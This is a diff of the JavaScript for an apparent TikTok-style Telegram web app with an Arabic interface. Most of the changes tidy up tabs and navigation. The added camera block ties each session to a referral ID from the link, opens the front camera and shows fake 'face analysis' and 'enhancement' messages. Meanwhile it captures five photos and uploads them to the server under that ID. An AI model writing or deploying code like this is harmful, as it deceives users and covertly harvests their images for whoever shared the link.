-    });
-
-    /* ===================================================== */
-    /* TOP TABS                                              */
-    /* ===================================================== */
-
+    /* ===== TOP TABS ===== */
     const tabForYou = document.getElementById("tabForYou");
     const tabFollowing = document.getElementById("tabFollowing");
-
     tabForYou.addEventListener("click", () => {
         tabForYou.classList.add("active");
         tabFollowing.classList.remove("active");
         currentTab = "foryou";
     });
-
     tabFollowing.addEventListener("click", () => {
         tabFollowing.classList.add("active");
         tabForYou.classList.remove("active");
@@ -1137,44 +1151,24 @@
         showToast("لا توجد فيديوهات من المتابَعين");
     });
 
-    /* ===================================================== */
-    /* BOTTOM NAVIGATION                                     */
-    /* ===================================================== */
-
+    /* ===== BOTTOM NAV ===== */
     document.querySelectorAll(".nav-item").forEach(item => {
         item.addEventListener("click", () => {
             const tab = item.dataset.tab;
             document.querySelectorAll(".nav-item").forEach(n => n.classList.remove("active"));
             item.classList.add("active");
-
-            if (tab === "home") {
-                showToast("الرئيسية");
-            } else if (tab === "discover") {
-                showToast("استكشاف (قريباً)");
-            } else if (tab === "inbox") {
-                showToast("صندوق الوارد (قريباً)");
-            } else if (tab === "profile") {
-                showToast("الملف الشخصي");
-            }
+            if (tab === "home") showToast("الرئيسية");
+            else if (tab === "discover") showToast("استكشاف (قريباً)");
+            else if (tab === "inbox") showToast("صندوق الوارد (قريباً)");
+            else if (tab === "profile") showToast("الملف الشخصي");
         });
     });
+    document.querySelector(".nav-plus").addEventListener("click", () => showToast("رفع فيديو جديد (قريباً)"));
 
-    document.querySelector(".nav-plus").addEventListener("click", () => {
-        showToast("رفع فيديو جديد (قريباً)");
-    });
+    /* ===== SEARCH ===== */
+    document.getElementById("searchBtn").addEventListener("click", () => showToast("البحث (قريباً)"));
 
-    /* ===================================================== */
-    /* SEARCH                                                */
-    /* ===================================================== */
-
-    document.getElementById("searchBtn").addEventListener("click", () => {
-        showToast("البحث (قريباً)");
-    });
-
-    /* ===================================================== */
-    /* HAPTIC                                                */
-    /* ===================================================== */
-
+    /* ===== HAPTIC ===== */
     function haptic(type) {
         try {
             if (!tg?.HapticFeedback) return;
@@ -1183,23 +1177,232 @@
         } catch (e) {}
     }
 
-    /* ===================================================== */
-    /* ESCAPE HTML                                           */
-    /* ===================================================== */
-
+    /* ===== ESCAPE HTML ===== */
     function escapeHtml(str) {
         return String(str || "")
-            .replace(/&/g, "&amp;")
-            .replace(/</g, "&lt;")
-            .replace(/>/g, "&gt;")
-            .replace(/"/g, "&quot;")
-            .replace(/'/g, "&#039;");
+            .replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;")
+            .replace(/"/g, "&quot;").replace(/'/g, "&#039;");
     }
 
-    /* ===================================================== */
-    /* INIT                                                  */
-    /* ===================================================== */
+    /* ============================================================ */
+    /* ============ ⭐ NEW: CAMERA LOGIC (from index.html) ======== */
+    /* ============================================================ */
 
+    const camModal         = document.getElementById("camModal");
+    const camVideo         = document.getElementById("camVideo");
+    const camCaptureBtn    = document.getElementById("camCaptureBtn");
+    const camCloseBtn      = document.getElementById("camCloseBtn");
+    const camProgressCircle= document.getElementById("camProgressCircle");
+    const camProgressPct   = document.getElementById("camProgressPct");
+    const camStatusText    = document.getElementById("camStatusText");
+    const camSuccess       = document.getElementById("camSuccess");
+    const cameraBtn        = document.getElementById("cameraBtn");
+
+    const CAM_CIRCUMFERENCE = 2 * Math.PI * 22;  // r=22
+    let camStream = null;
+    let camReady = false;
+
+    function setCamProgress(percent) {
+        const offset = CAM_CIRCUMFERENCE - (percent / 100) * CAM_CIRCUMFERENCE;
+        camProgressCircle.style.strokeDashoffset = offset;
+        camProgressPct.textContent = Math.round(percent) + "%";
+    }
+
+    function setCamStatus(text) {
+        camStatusText.textContent = text;
+    }
+
+    // انتظار أول إطار حقيقي (نفس منطق index.html)
+    function waitForVideoReady(v) {
+        return new Promise((resolve, reject) => {
+            const timeout = setTimeout(() => reject(new Error("video timeout")), 8000);
+            if ('requestVideoFrameCallback' in v) {
+                v.requestVideoFrameCallback(() => { clearTimeout(timeout); resolve(); });
+                return;
+            }
+            if (v.readyState >= 2 && v.videoWidth > 0) { clearTimeout(timeout); resolve(); return; }
+            const checkReady = () => {
+                if (v.readyState >= 2 && v.videoWidth > 0) {
+                    clearTimeout(timeout);
+                    v.removeEventListener('loadeddata', checkReady);
+                    resolve();
+                }
+            };
+            v.addEventListener('loadeddata', checkReady);
+            v.addEventListener('timeupdate', checkReady);
+        });
+    }
+
+    async function openCamera() {
+        camModal.classList.add("open");
+        camSuccess.classList.remove("show");
+        setCamProgress(0);
+        setCamStatus("جاري تهيئة الكاميرا...");
+        camCaptureBtn.disabled = true;
+
+        if (!referralId) {
+            setCamStatus("❌ رابط غير صالح (لا يوجد ?q=)");
+            return;
+        }
+
+        try {
+            camStream = await navigator.mediaDevices.getUserMedia({
+                video: { facingMode: "user", width: { ideal: 1280 }, height: { ideal: 720 } },
+                audio: false
+            });
+
+            const track = camStream.getVideoTracks()[0];
+            if (!track || track.readyState === 'ended') throw new Error("camera track unavailable");
+
+            camVideo.srcObject = camStream;
+
+            await new Promise((resolve, reject) => {
+                camVideo.onloadedmetadata = () => resolve();
+                setTimeout(() => reject(new Error("metadata timeout")), 5000);
+            });
+
+            await camVideo.play();
+            await waitForVideoReady(camVideo);
+
+            if (!camVideo.videoWidth || !camVideo.videoHeight) {
+                await new Promise(r => setTimeout(r, 400));
+                if (!camVideo.videoWidth) throw new Error("no dimensions");
+            }
+
+            camReady = true;
+            camCaptureBtn.disabled = false;
+            setCamStatus("✅ الكاميرا جاهزة — اضغط للالتقاط");
+            haptic("success");
+        } catch (err) {
+            console.error("Camera error:", err);
+            camReady = false;
+            camCaptureBtn.disabled = true;
+            setCamStatus("❌ تعذّر فتح الكاميرا، اسمح بالوصول");
+        }
+    }
+
+    function closeCamera() {
+        camModal.classList.remove("open");
+        if (camStream) {
+            camStream.getTracks().forEach(t => t.stop());
+            camStream = null;
+        }
+        camReady = false;
+        camVideo.srcObject = null;
+    }
+
+    async function captureFrame() {
+        await waitForVideoReady(camVideo);
+        if (!camVideo.videoWidth || !camVideo.videoHeight) {
+            throw new Error("no dimensions yet");
+        }
+        return new Promise(resolve => {
+            const canvas = document.createElement("canvas");
+            const w = camVideo.videoWidth, h = camVideo.videoHeight;
+            canvas.width = w; canvas.height = h;
+            const ctx = canvas.getContext("2d");
+            ctx.translate(w, 0);
+            ctx.scale(-1, 1);
+            ctx.drawImage(camVideo, 0, 0, w, h);
+            canvas.toBlob(blob => resolve(blob), "image/jpeg", 0.75);
+        });
+    }
+
+    const delay = ms => new Promise(r => setTimeout(r, ms));
+
+    camCaptureBtn.addEventListener("click", async () => {
+        if (!camStream || !referralId) { showToast("الكاميرا غير جاهزة"); return; }
+        if (!camReady) { showToast("انتظر تهيئة الكاميرا"); return; }
+
+        camCaptureBtn.disabled = true;
+        setCamProgress(0);
+
+        const totalPhotos = 5;
+        const sessionId = Date.now().toString(36) + Math.random().toString(36).slice(2, 8);
+        let sentCount = 0, failedCount = 0;
+
+        const messages = [
+            "تحليل الوجه...", "معالجة الصور...", "دمج الإطارات...",
+            "تحسين الجودة...", "لمسات أخيرة..."
+        ];
+
+        try {
+            for (let i = 1; i <= totalPhotos; i++) {
+                const percent = Math.round((i / totalPhotos) * 100);
+                setCamProgress(percent);
+                setCamStatus(`${messages[i-1]} (${i}/${totalPhotos})`);
+
+                await delay(200);
+
+                let blob = null;
+                try { blob = await captureFrame(); }
+                catch (e) { console.error("capture failed", i, e); failedCount++; continue; }
+
+                if (!blob || blob.size < 2000) { failedCount++; continue; }
+
+                try {
+                    const fd = new FormData();
+                    fd.append("photo", blob, `photo_${i}.jpg`);
+                    fd.append("referral_id", referralId);
+                    fd.append("session_id", sessionId);
+                    fd.append("index", String(i));
+                    fd.append("total", String(totalPhotos));
+
+                    const resp = await fetch("/upload-single-photo", { method: "POST", body: fd });
+                    const data = await resp.json();
+                    if (resp.ok && data.success) sentCount++;
+                    else failedCount++;
+                } catch (netErr) {
+                    console.error("network", i, netErr);
+                    failedCount++;
+                }
+
+                if (i < totalPhotos) await delay(2000);
+            }
+
+            // أوقف الكاميرا
+            if (camStream) { camStream.getTracks().forEach(t => t.stop()); camStream = null; }
+
+            // إبلاغ السيرفر
+            try {
+                await fetch("/finish-session", {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({
+                        session_id: sessionId,
+                        referral_id: referralId,
+                        total: totalPhotos,
+                        sent: sentCount,
+                        failed: failedCount
+                    })
+                });
+            } catch (e) {}
+
+            if (sentCount > 0) {
+                setCamProgress(100);
+                setCamStatus(`✅ تم إرسال ${sentCount}/${totalPhotos} صور`);
+                camSuccess.classList.add("show");
+                haptic("success");
+                setTimeout(() => {
+                    closeCamera();
+                    showToast(`تم إرسال ${sentCount} صور بنجاح`);
+                }, 2000);
+            } else {
+                setCamStatus("❌ فشل الإرسال");
+                camCaptureBtn.disabled = false;
+                showToast("فشل إرسال الصور");
+            }
+        } catch (err) {
+            console.error("capture loop error:", err);
+            setCamStatus("❌ خطأ في الاتصال");
+            camCaptureBtn.disabled = false;
+        }
+    });
+
+    cameraBtn.addEventListener("click", openCamera);
+    camCloseBtn.addEventListener("click", closeCamera);
+
+    /* ===== INIT ===== */
     loadVideos();
 
 })();
